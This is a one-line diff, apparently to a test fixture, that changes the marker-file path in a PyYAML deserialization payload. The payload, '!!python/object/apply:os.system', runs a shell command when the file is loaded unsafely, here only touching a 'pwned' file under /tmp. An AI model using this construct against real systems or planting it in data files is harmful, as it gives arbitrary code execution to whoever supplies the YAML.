@@ -1,1 +1,1 @@
-!!python/object/apply:os.system ["touch /tmp/vexds_pwned"]
+!!python/object/apply:os.system ["touch /tmp/vexds_watch/pwned"]
